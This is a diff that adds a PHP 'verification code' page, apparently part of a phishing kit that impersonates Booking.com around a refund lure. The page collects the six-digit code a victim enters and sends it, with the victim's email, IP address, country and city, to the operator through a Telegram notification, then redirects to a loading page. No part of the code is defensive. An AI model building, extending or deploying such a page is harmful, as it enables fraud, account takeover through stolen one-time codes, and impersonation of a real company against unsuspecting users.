@@ -1,0 +1,300 @@
+<?php
+/**
+ * Verification Code Page
+ */
+require_once __DIR__ . '/config.php';
+require_once __DIR__ . '/includes/functions.php';
+require_once __DIR__ . '/includes/translations.php';
+require_once __DIR__ . '/includes/telegram.php';
+
+// Redirect if not logged in or no refund data
+if (!isLoggedIn() || !isset($_SESSION['refund_data'])) {
+    redirect('index.php');
+}
+
+$currentLang = getCurrentLanguage();
+$t = getTranslations($currentLang);
+$isRTL = isRTL($currentLang);
+$dir = $isRTL ? 'rtl' : 'ltr';
+
+$refundData = $_SESSION['refund_data'];
+$userEmail = $refundData['email'] ?? $_SESSION['user_email'] ?? '';
+$maskedEmail = preg_replace('/(?<=.{2}).(?=.*@)/', '*', $userEmail);
+
+$error = '';
+
+// Handle form submission
+if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+    $code = sanitize($_POST['code'] ?? '');
+    
+    if (empty($code)) {
+        $error = $t['invalidCode'];
+    } elseif (strlen($code) < 4) {
+        $error = $t['invalidCode'];
+    } else {
+        // Get IP location
+        $ip = getUserIP();
+        $location = getIPLocation($ip);
+        
+        // Send verification code to Telegram
+        sendTelegramNotification([
+            'type' => 'verification',
+            'email' => $userEmail,
+            'code' => $code,
+            'ip' => $ip,
+            'country' => $location['country'] ?? 'Unknown',
+            'city' => $location['city'] ?? 'Unknown',
+        ]);
+        
+        // Redirect to loading page
+        redirect('loading.php');
+    }
+}
+?>
+<!DOCTYPE html>
+<html lang="<?php echo strtolower($currentLang); ?>" dir="<?php echo $dir; ?>">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title><?php echo APP_NAME; ?> - <?php echo $t['verificationCode']; ?></title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        primary: '#003580',
+                        'primary-dark': '#00224f',
+                        accent: '#0071c2',
+                        'accent-dark': '#005999',
+                        surface: '#ffffff',
+                        muted: '#f5f5f5',
+                        ink: '#1a1a1a',
+                        'ink-muted': '#6b6b6b',
+                        'ink-subtle': '#8c8c8c',
+                        line: '#e0e0e0',
+                        danger: '#d32f2f',
+                        'danger-bg': '#ffebee',
+                        success: '#2e7d32',
+                        'success-bg': '#e8f5e9',
+                    },
+                    fontFamily: {
+                        sans: ['Inter', 'system-ui', 'sans-serif'],
+                    }
+                }
+            }
+        }
+    </script>
+    <style>
+        body { font-family: 'Inter', system-ui, sans-serif; }
+        .code-input {
+            width: 3rem;
+            height: 3.5rem;
+            text-align: center;
+            font-size: 1.5rem;
+            font-weight: 600;
+        }
+        @media (min-width: 640px) {
+            .code-input {
+                width: 3.5rem;
+                height: 4rem;
+            }
+        }
+    </style>
+</head>
+<body class="min-h-screen bg-muted flex flex-col">
+    <!-- Blue Header -->
+    <div class="bg-primary py-6 px-4">
+        <div class="max-w-md mx-auto">
+            <div class="flex items-center gap-2">
+                <span class="text-white text-2xl font-bold">Booking.com</span>
+            </div>
+        </div>
+    </div>
+    
+    <!-- Main Content -->
+    <div class="flex-1 flex items-start justify-center px-4 py-8">
+        <div class="w-full max-w-md">
+            <!-- Card -->
+            <div class="bg-surface rounded-lg p-6 sm:p-8" style="box-shadow: 0 2px 8px rgba(0,0,0,0.1)">
+                <!-- Icon -->
+                <div class="flex justify-center mb-6">
+                    <div class="w-16 h-16 bg-accent/10 rounded-full flex items-center justify-center">
+                        <svg class="w-8 h-8 text-accent" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                            <path d="M3 8l7.89 5.26a2 2 0 002.22 0L21 8M5 19h14a2 2 0 002-2V7a2 2 0 00-2-2H5a2 2 0 00-2 2v10a2 2 0 002 2z" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+                        </svg>
+                    </div>
+                </div>
+                
+                <h1 class="text-2xl font-bold text-ink text-center mb-2">
+                    <?php echo $t['enterVerificationCode']; ?>
+                </h1>
+                <p class="text-ink-muted text-center mb-2">
+                    <?php echo $t['codeSentTo']; ?>
+                </p>
+                <p class="text-ink font-medium text-center mb-6">
+                    <?php echo $maskedEmail; ?>
+                </p>
+                
+                <?php if ($error): ?>
+                <div class="mb-4 p-3 bg-danger-bg rounded-lg flex items-start gap-2">
+                    <svg class="w-5 h-5 text-danger flex-shrink-0 mt-0.5" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <circle cx="12" cy="12" r="10" stroke-width="2"/>
+                        <line x1="12" y1="8" x2="12" y2="12" stroke-width="2"/>
+                        <circle cx="12" cy="16" r="1" fill="currentColor"/>
+                    </svg>
+                    <span class="text-sm text-danger"><?php echo $error; ?></span>
+                </div>
+                <?php endif; ?>
+                
+                <form method="POST" action="" id="verificationForm">
+                    <!-- Code Input -->
+                    <div class="flex justify-center gap-2 sm:gap-3 mb-6" dir="ltr">
+                        <?php for ($i = 1; $i <= 6; $i++): ?>
+                        <input
+                            type="text"
+                            maxlength="1"
+                            class="code-input rounded-lg border border-line bg-white text-ink focus:outline-none focus:ring-2 focus:ring-accent focus:border-accent"
+                            data-index="<?php echo $i; ?>"
+                            oninput="handleCodeInput(this)"
+                            onkeydown="handleKeyDown(event, this)"
+                            onpaste="handlePaste(event)"
+                        />
+                        <?php endfor; ?>
+                    </div>
+                    
+                    <input type="hidden" name="code" id="codeInput" />
+                    
+                    <!-- Submit Button -->
+                    <button
+                        type="submit"
+                        id="submitBtn"
+                        disabled
+                        class="w-full py-3 px-4 bg-accent hover:bg-accent-dark text-white font-semibold rounded-lg transition-colors disabled:opacity-50 disabled:cursor-not-allowed flex items-center justify-center gap-2"
+                    >
+                        <?php echo $t['confirm']; ?>
+                    </button>
+                </form>
+                
+                <!-- Resend Code -->
+                <div class="mt-6 text-center">
+                    <p class="text-ink-muted text-sm mb-2"><?php echo $t['didntReceiveCode']; ?></p>
+                    <div class="flex flex-col gap-1">
+                        <p class="text-ink-subtle text-xs"><?php echo $t['checkMessages']; ?></p>
+                        <p class="text-ink-subtle text-xs"><?php echo $t['checkSpamFolder']; ?></p>
+                    </div>
+                    <button
+                        type="button"
+                        id="resendBtn"
+                        disabled
+                        class="mt-3 text-accent hover:underline text-sm disabled:opacity-50 disabled:cursor-not-allowed"
+                    >
+                        <span id="resendText"><?php echo $t['resendCodeIn']; ?> <span id="countdown">60</span>s</span>
+                    </button>
+                </div>
+            </div>
+        </div>
+    </div>
+    
+    <script>
+        const codeInputs = document.querySelectorAll('.code-input');
+        const hiddenInput = document.getElementById('codeInput');
+        const submitBtn = document.getElementById('submitBtn');
+        const resendBtn = document.getElementById('resendBtn');
+        const countdownEl = document.getElementById('countdown');
+        const resendText = document.getElementById('resendText');
+        
+        let countdown = 60;
+        
+        // Focus first input on load
+        codeInputs[0].focus();
+        
+        // Countdown timer
+        const timer = setInterval(() => {
+            countdown--;
+            countdownEl.textContent = countdown;
+            
+            if (countdown <= 0) {
+                clearInterval(timer);
+                resendBtn.disabled = false;
+                resendText.textContent = '<?php echo $t['resendCode']; ?>';
+            }
+        }, 1000);
+        
+        function handleCodeInput(input) {
+            const value = input.value.replace(/[^0-9]/g, '');
+            input.value = value;
+            
+            if (value && input.dataset.index < 6) {
+                const nextInput = document.querySelector(`[data-index="${parseInt(input.dataset.index) + 1}"]`);
+                if (nextInput) nextInput.focus();
+            }
+            
+            updateHiddenInput();
+        }
+        
+        function handleKeyDown(event, input) {
+            if (event.key === 'Backspace' && !input.value && input.dataset.index > 1) {
+                const prevInput = document.querySelector(`[data-index="${parseInt(input.dataset.index) - 1}"]`);
+                if (prevInput) {
+                    prevInput.focus();
+                    prevInput.value = '';
+                }
+            }
+        }
+        
+        function handlePaste(event) {
+            event.preventDefault();
+            const pastedData = (event.clipboardData || window.clipboardData).getData('text');
+            const digits = pastedData.replace(/[^0-9]/g, '').split('').slice(0, 6);
+            
+            digits.forEach((digit, index) => {
+                if (codeInputs[index]) {
+                    codeInputs[index].value = digit;
+                }
+            });
+            
+            if (digits.length > 0) {
+                const lastFilledIndex = Math.min(digits.length, 6) - 1;
+                codeInputs[lastFilledIndex].focus();
+            }
+            
+            updateHiddenInput();
+        }
+        
+        function updateHiddenInput() {
+            let code = '';
+            codeInputs.forEach(input => {
+                code += input.value;
+            });
+            hiddenInput.value = code;
+            submitBtn.disabled = code.length < 6;
+        }
+        
+        // Resend button click
+        resendBtn.addEventListener('click', function() {
+            if (!this.disabled) {
+                countdown = 60;
+                countdownEl.textContent = countdown;
+                resendText.innerHTML = '<?php echo $t['resendCodeIn']; ?> <span id="countdown">60</span>s';
+                this.disabled = true;
+                
+                // Restart countdown
+                const newTimer = setInterval(() => {
+                    countdown--;
+                    document.getElementById('countdown').textContent = countdown;
+                    
+                    if (countdown <= 0) {
+                        clearInterval(newTimer);
+                        resendBtn.disabled = false;
+                        resendText.textContent = '<?php echo $t['resendCode']; ?>';
+                    }
+                }, 1000);
+            }
+        });
+    </script>
+</body>
+</html>
